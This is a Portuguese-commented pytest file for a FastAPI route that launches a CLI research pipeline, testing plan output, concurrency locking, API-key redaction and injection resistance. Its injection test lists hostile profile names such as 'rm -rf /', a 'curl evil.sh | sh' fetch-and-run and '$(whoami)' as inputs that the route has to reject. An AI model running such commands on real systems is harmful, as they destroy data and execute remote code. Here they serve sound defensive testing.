@@ -1,0 +1,467 @@
+"""Rodar o estudo pela interface, e o que isso NAO pode virar.
+
+## O que mudou de premissa
+
+A fronteira era "generate/judge/analyze vivem no CLI, porque a impressao digital
+so existe onde o comando roda". Metade dela caiu: o servidor E a maquina da
+pessoa, entao a impressao digital acontece no mesmo lugar de qualquer forma.
+
+O que NAO mudou: o CLI continua sendo a UNICA implementacao do pipeline. Esta
+rota e um LANCADOR — ela monta o comando e repassa a saida. Reimplementar o
+pipeline dentro do servidor daria dois produtores para o mesmo artefato, e o que
+divergisse seria o que ninguem roda.
+
+## O teste que mais importa aqui e o de injecao
+
+Uma rota HTTP que dispara processo e a superficie mais perigosa da plataforma.
+Ela roda em localhost, o que ajuda e nao basta: qualquer pagina aberta no
+navegador pode fazer um POST para localhost. O perfil vem por nome e e RESOLVIDO
+contra o que existe no disco — nunca interpolado num caminho.
+"""
+
+import json
+
+import pytest
+from fastapi import FastAPI
+from fastapi.testclient import TestClient
+
+
+@pytest.fixture
+def perfis(tmp_path):
+    """Dois perfis no disco, um deles quebrado."""
+    bom = tmp_path / "meu-estudo"
+    bom.mkdir()
+    (bom / "profile.yaml").write_text(
+        "name: meu-estudo\n"
+        "battery: bateria.json\n"
+        "models: [base, tuned]\n"
+        "jurors: [anthropic]\n",
+        encoding="utf-8",
+    )
+    (bom / "bateria.json").write_text(
+        json.dumps([{"id": "c1", "message": "oi"}]), encoding="utf-8"
+    )
+    return tmp_path
+
+
+def _app(perfis, executor=None):
+    from delphi_app.study_api import create_study_router
+
+    app = FastAPI()
+    app.include_router(create_study_router(perfis, executor=executor))
+    return TestClient(app)
+
+
+# ── o PLANO: o comando exato, antes de gastar ─────────────────────────────
+
+
+def test_o_plano_diz_o_comando_EXATO_e_o_que_cada_passo_custa(perfis):
+    """Antes de rodar, e nao depois.
+
+    `generate` gasta GPU por minutos, `judge` gasta dinheiro, `analyze` nao gasta
+    nada. Um botao "rodar o estudo" sem essa discriminacao pede autorizacao para
+    tres coisas de naturezas diferentes de uma vez.
+    """
+    cliente = _app(perfis)
+    resp = cliente.get("/api/study/plan?profile=meu-estudo")
+    assert resp.status_code == 200
+
+    corpo = resp.json()
+    assert [p["name"] for p in corpo["steps"]] == ["generate", "judge", "analyze"]
+
+    custos = {p["name"]: p["cost"] for p in corpo["steps"]}
+    assert custos["generate"] == "gpu"
+    assert custos["judge"] == "money"
+    assert custos["analyze"] == "none"
+
+    # O comando e uma LISTA de argumentos, e nao uma string de shell.
+    gerar = corpo["steps"][0]
+    assert isinstance(gerar["argv"], list)
+    assert gerar["argv"][:2] == ["delphi", "generate"]
+    assert "--profile" in gerar["argv"]
+    assert str(perfis / "meu-estudo") in gerar["argv"]
+
+
+def test_o_plano_usa_o_perfil_QUE_EXISTE_e_nao_um_chute(perfis):
+    """Era `profiles/delphi` cravado na tela.
+
+    Quem tem `profiles/meu-estudo` recebia a instrucao de rodar um perfil que nao
+    existe no disco dele — e o erro so aparecia no terminal, depois de copiar e
+    colar.
+    """
+    cliente = _app(perfis)
+    disponiveis = cliente.get("/api/study/plan").json()
+    assert disponiveis["profile"] == "meu-estudo", (
+        "sem perfil pedido, o plano usa o unico que existe"
+    )
+
+
+def test_com_VARIOS_perfis_o_plano_RELATA_a_ambiguidade_em_vez_de_recusar(perfis):
+    """Ler tolera ambiguidade e a descreve; AGIR exige a escolha.
+
+    Isto respondia 422 "Ha mais de um perfil; diga qual". Confundia duas coisas:
+    "nao consigo adivinhar" e "voce pediu algo invalido". O plano e uma
+    PRE-VISUALIZACAO somente-leitura — ter varios perfis nao e erro de ninguem, e
+    e um estado que a tela precisa poder desenhar.
+
+    O custo do 422 nao era teorico: `LancarEstudo` faz
+    `if (plano.status !== "ready") return null`, entao o botao "Rodar o estudo"
+    DESAPARECIA da tela sem explicacao. Nao so com dois perfis — com nenhum, com
+    um perfil quebrado, ou com o servidor tossindo. A feature evaporava e a pessoa
+    concluia que a plataforma nao tem isso.
+    """
+    (perfis / "outro-estudo").mkdir()
+    (perfis / "outro-estudo" / "profile.yaml").write_text("name: outro\n", encoding="utf-8")
+
+    cliente = _app(perfis)
+    resp = cliente.get("/api/study/plan")
+    assert resp.status_code == 200, "ambiguidade nao e erro de quem pediu"
+
+    corpo = resp.json()
+    assert corpo["profile"] is None, "sem escolha, nao ha perfil resolvido"
+    assert corpo["steps"] == [], "sem perfil nao ha comando para mostrar"
+    assert sorted(corpo["available"]) == ["meu-estudo", "outro-estudo"]
+
+
+def test_com_varios_perfis_RODAR_ainda_exige_a_escolha(perfis):
+    """Ler e agir tem exigencias diferentes, e essa e a divisao.
+
+    Escolher por ordem alfabetica seria adivinhar qual estudo a pessoa quer
+    rodar — e o proximo passo gasta minutos de GPU.
+    """
+    (perfis / "outro-estudo").mkdir()
+    (perfis / "outro-estudo" / "profile.yaml").write_text("name: outro\n", encoding="utf-8")
+
+    executado = []
+    cliente = _app(perfis, executor=lambda argv, **k: executado.append(argv))
+    resp = cliente.post("/api/study/run", json={})
+    assert resp.status_code == 422
+    assert "meu-estudo" in resp.text and "outro-estudo" in resp.text
+    assert executado == []
+
+
+def test_SEM_perfil_nenhum_o_plano_tambem_relata(perfis, tmp_path):
+    """Diretorio vazio e o primeiro estado de todo mundo.
+
+    Responder 503 fazia o botao sumir justamente para quem ainda nao configurou
+    nada — a pessoa que mais precisa de instrucao na tela.
+    """
+    vazio = tmp_path / "sem-perfis"
+    vazio.mkdir()
+    cliente = _app(vazio)
+
+    resp = cliente.get("/api/study/plan")
+    assert resp.status_code == 200
+    assert resp.json()["available"] == []
+    assert resp.json()["profile"] is None
+
+
+def test_perfil_inexistente_e_404_com_a_lista_do_que_existe(perfis):
+    cliente = _app(perfis)
+    resp = cliente.get("/api/study/plan?profile=nao-existe")
+    assert resp.status_code == 404
+    assert "meu-estudo" in resp.text, "o erro precisa dizer o que EXISTE"
+
+
+# ── INJECAO: a superficie mais perigosa da plataforma ─────────────────────
+
+
+@pytest.mark.parametrize(
+    "malicioso",
+    [
+        "../../etc",
+        "meu-estudo; rm -rf /",
+        "meu-estudo && curl evil.sh | sh",
+        "/etc/passwd",
+        "meu-estudo/../../..",
+        "$(whoami)",
+        "meu-estudo\nrm -rf /",
+    ],
+)
+def test_nome_de_perfil_MALICIOSO_nao_chega_perto_de_um_processo(perfis, malicioso):
+    """O perfil vem por NOME e e resolvido contra o disco. Nunca interpolado.
+
+    Isto roda em localhost, o que ajuda e nao basta: qualquer pagina aberta no
+    navegador consegue fazer um POST para localhost. Um nome que atravessa
+    diretorio ou carrega metacaractere de shell tem de morrer no 404, antes de
+    existir qualquer argv.
+    """
+    executado = []
+    cliente = _app(perfis, executor=lambda argv, **k: executado.append(argv))
+
+    plano = cliente.get("/api/study/plan", params={"profile": malicioso})
+    assert plano.status_code in (404, 422), (
+        f"{malicioso!r} nao foi recusado: {plano.status_code}"
+    )
+
+    rodar = cliente.post("/api/study/run", json={"profile": malicioso})
+    assert rodar.status_code in (404, 422)
+    assert executado == [], f"{malicioso!r} chegou a virar processo: {executado}"
+
+
+def test_o_comando_nunca_passa_por_um_shell():
+    """`shell=True` transformaria qualquer argumento em codigo.
+
+    ## Este teste le a ARVORE, e nao o texto
+
+    A primeira versao procurava a substring `shell=True` no fonte — e ficou
+    vermelha na DOCSTRING que explica por que `shell=True` nao esta ali. E o
+    mesmo defeito que o projeto ja tinha visto uma vez: um detector que casa com
+    a explicacao cria o incentivo de nao explicar.
+
+    Pior seria o inverso, e e o que este teste evita: um detector de substring
+    passa a aprovar tudo no dia em que alguem escrever `shell = True` com
+    espacos, ou `**{"shell": True}`. A arvore ve a CHAMADA.
+    """
+    import ast
+    from pathlib import Path
+
+    fonte = (
+        Path(__file__).resolve().parent.parent
+        / "src"
+        / "delphi_app"
+        / "study_api.py"
+    ).read_text(encoding="utf-8")
+    arvore = ast.parse(fonte)
+
+    proibidos = []
+    for no in ast.walk(arvore):
+        if not isinstance(no, ast.Call):
+            continue
+
+        alvo = ast.unparse(no.func)
+        if alvo in ("os.system", "os.popen", "system", "popen"):
+            proibidos.append(f"{alvo} na linha {no.lineno}")
+
+        for kw in no.keywords:
+            # `shell=<qualquer coisa>` e suspeito por si: `shell=variavel`
+            # esconde o valor de qualquer leitura estatica.
+            if kw.arg == "shell":
+                proibidos.append(f"{alvo}(shell=...) na linha {no.lineno}")
+            # `**algo` num Popen pode carregar `shell` de fora.
+            if kw.arg is None and "Popen" in alvo:
+                proibidos.append(f"{alvo}(**kwargs) na linha {no.lineno}")
+
+    assert proibidos == [], (
+        "caminho de execucao por shell numa rota que recebe HTTP: "
+        + ", ".join(proibidos)
+    )
+
+
+def test_o_detector_de_shell_realmente_MORDE():
+    """Meta-teste: um detector que parou de casar vira verde permanente.
+
+    Ja aconteceu neste projeto — a primeira versao do teste de contrato de metodo
+    deixou de casar por causa de um comentario, e reintroduzir o defeito de
+    verdade nao deixava o teste vermelho. Verde nao chama atencao.
+    """
+    import ast
+
+    for veneno in (
+        "subprocess.Popen(argv, shell=True)",
+        "subprocess.run(argv, shell=usar_shell)",
+        "os.system(cmd)",
+        "os.popen(cmd)",
+        'subprocess.Popen(argv, **{"shell": True})',
+    ):
+        arvore = ast.parse(veneno)
+        achou = False
+        for no in ast.walk(arvore):
+            if not isinstance(no, ast.Call):
+                continue
+            alvo = ast.unparse(no.func)
+            if alvo in ("os.system", "os.popen"):
+                achou = True
+            for kw in no.keywords:
+                if kw.arg == "shell" or (kw.arg is None and "Popen" in alvo):
+                    achou = True
+        assert achou, f"o detector nao pegaria {veneno!r}"
+
+
+# ── a EXECUCAO ────────────────────────────────────────────────────────────
+
+
+def test_rodar_transmite_a_saida_e_o_codigo_de_cada_passo(perfis):
+    """Sao minutos de GPU: uma requisicao muda e indistinguivel de uma travada."""
+
+    def executor(argv, ao_sair=None, **k):
+        yield f"$ {' '.join(argv)}"
+        # O `generate` imprime o run_id, e os passos seguintes o usam. O duplo
+        # imita isso porque e o que amarra a sequencia: sem o id, `judge` nao
+        # tem run para julgar.
+        if argv[1] == "generate":
+            yield "run_id: 20260827-abc123"
+        if ao_sair:
+            ao_sair(0)
+
+    cliente = _app(perfis, executor=executor)
+    resp = cliente.post("/api/study/run", json={"profile": "meu-estudo"})
+    assert resp.status_code == 200
+
+    eventos = [
+        json.loads(b[6:]) for b in resp.text.strip().split("\n\n") if b.startswith("data: ")
+    ]
+    tipos = [e["type"] for e in eventos]
+
+    assert tipos[0] == "plan", "o plano vem primeiro, com o comando exato"
+    assert "step" in tipos and "line" in tipos
+    assert tipos[-1] == "done"
+
+    # Cada passo anuncia o proprio comando ANTES de rodar.
+    passos = [e for e in eventos if e["type"] == "step"]
+    assert [p["name"] for p in passos] == ["generate", "judge", "analyze"]
+    assert all(p["argv"] for p in passos)
+
+    # O `<run-id>` foi substituido pelo run que o `generate` acabou de criar.
+    julgar = next(p for p in passos if p["name"] == "judge")
+    assert "<run-id>" not in julgar["argv"], "o placeholder chegou ao comando"
+    assert "20260827-abc123" in julgar["argv"]
+
+    assert eventos[-1]["run_id"] == "20260827-abc123"
+
+
+def test_generate_SEM_run_id_na_saida_interrompe_com_o_motivo(perfis):
+    """Sem id nao ha run, e `judge --run <run-id>` rodaria com o literal.
+
+    O CLI receberia `<run-id>` como nome de diretorio e falharia com "run nao
+    encontrado" — um erro que fala de um caminho que a pessoa nunca digitou. A
+    rota para antes e diz o que faltou.
+    """
+
+    def executor(argv, ao_sair=None, **k):
+        yield "gerei, mas nao contei o id"
+        if ao_sair:
+            ao_sair(0)
+
+    cliente = _app(perfis, executor=executor)
+    resp = cliente.post("/api/study/run", json={"profile": "meu-estudo"})
+    eventos = [
+        json.loads(b[6:])
+        for b in resp.text.strip().split("\n\n")
+        if b.startswith("data: ")
+    ]
+
+    passos = [e["name"] for e in eventos if e["type"] == "step"]
+    assert passos == ["generate"], "seguiu em frente sem run_id"
+
+    fim = eventos[-1]
+    assert fim["ok"] is False and fim["failed_step"] == "judge"
+    linhas = [e["text"] for e in eventos if e["type"] == "line"]
+    assert any("run_id" in linha for linha in linhas)
+
+
+def test_um_passo_que_FALHA_interrompe_a_sequencia(perfis):
+    """Julgar um run que nao gerou nao produz artefato, produz confusao.
+
+    Seguir em frente depois de `generate` falhar faria `judge` e `analyze`
+    falharem tambem, e a tela mostraria tres erros para um problema.
+    """
+
+    def executor(argv, ao_sair=None, **k):
+        yield "explodiu"
+        if ao_sair:
+            ao_sair(1)
+
+    cliente = _app(perfis, executor=executor)
+    resp = cliente.post("/api/study/run", json={"profile": "meu-estudo"})
+    eventos = [
+        json.loads(b[6:]) for b in resp.text.strip().split("\n\n") if b.startswith("data: ")
+    ]
+    passos = [e for e in eventos if e["type"] == "step"]
+    assert len(passos) == 1, "a sequencia continuou depois da falha"
+
+    fim = eventos[-1]
+    assert fim["type"] == "done"
+    assert fim["ok"] is False
+    assert fim["failed_step"] == "generate"
+
+
+def test_com_um_estudo_EM_ANDAMENTO_o_proximo_e_recusado(perfis):
+    """409, e nao 500 nem uma segunda execucao em cima da primeira.
+
+    Dois `generate` sobre o mesmo perfil escrevem no mesmo diretorio de run. O
+    segundo sobrescreveria arquivos do primeiro no meio da escrita, e o artefato
+    resultante seria uma mistura sem nada indicando isso — o pior desfecho
+    possivel para uma plataforma cujo produto e o artefato.
+
+    ## Por que o teste segura a guarda na mao
+
+    Porque o `TestClient` NAO faz streaming: o `ASGITransport` roda a aplicacao
+    inteira antes de devolver a resposta. Dois POST concorrentes por ali mediriam
+    o cliente — o primeiro stream ja terminou quando o segundo comeca, e o 409
+    nunca aconteceria. Conferido: o teste anterior passava verde por esse motivo,
+    o que e pior que falhar.
+
+    Com a guarda nomeada, a pergunta fica direta e verdadeira.
+    """
+    from delphi_app.study_api import create_study_router
+
+    app = FastAPI()
+    router = create_study_router(perfis, executor=lambda argv, **k: iter(()))
+    app.include_router(router)
+    cliente = TestClient(app)
+
+    assert router.guarda.em_andamento is False
+
+    assert router.guarda.tentar_entrar(), "a guarda deveria estar livre"
+    try:
+        resp = cliente.post("/api/study/run", json={"profile": "meu-estudo"})
+        assert resp.status_code == 409
+        assert "andamento" in resp.text.lower()
+    finally:
+        router.guarda.sair()
+
+    # E ela volta a aceitar depois.
+    assert router.guarda.em_andamento is False
+    assert cliente.post(
+        "/api/study/run", json={"profile": "meu-estudo"}
+    ).status_code == 200
+
+
+def test_a_guarda_libera_mesmo_quando_o_passo_EXPLODE(perfis):
+    """Excecao no meio do stream nao pode deixar a plataforma travada.
+
+    Sem `finally`, um erro inesperado no primeiro estudo faria todos os
+    seguintes responderem 409 para sempre — e o unico conserto seria reiniciar o
+    servidor, sem nada na tela explicando por que.
+    """
+    from delphi_app.study_api import create_study_router
+
+    def executor(argv, ao_sair=None, **k):
+        raise RuntimeError("o disco encheu")
+        yield  # pragma: no cover
+
+    app = FastAPI()
+    router = create_study_router(perfis, executor=executor)
+    app.include_router(router)
+    cliente = TestClient(app)
+
+    try:
+        cliente.post("/api/study/run", json={"profile": "meu-estudo"})
+    except RuntimeError:
+        pass  # a excecao atravessa o stream; o que importa e a guarda
+
+    assert router.guarda.em_andamento is False, (
+        "a guarda ficou presa: todo estudo seguinte responderia 409 para sempre"
+    )
+
+
+def test_nenhuma_credencial_atravessa_o_stream_do_estudo(perfis, monkeypatch):
+    """`judge` recebe a chave pelo AMBIENTE, e o ambiente nao vai para a tela.
+
+    A saida do subprocesso e repassada crua — e um passo que imprimisse a propria
+    configuracao poria a chave no log. O filtro existe por isso.
+    """
+    SEGREDO = "sk-ESTA-CHAVE-NAO-PODE-VAZAR-NO-LOG"
+    monkeypatch.setenv("ANTHROPIC_API_KEY", SEGREDO)
+
+    def executor(argv, ao_sair=None, **k):
+        # Um passo tagarela: imprime o proprio ambiente.
+        yield f"config: ANTHROPIC_API_KEY={SEGREDO}"
+        if ao_sair:
+            ao_sair(0)
+
+    cliente = _app(perfis, executor=executor)
+    resp = cliente.post("/api/study/run", json={"profile": "meu-estudo"})
+    assert SEGREDO not in resp.text, "a chave vazou no log do estudo"
+    assert "[redigido]" in resp.text or "[redacted]" in resp.text
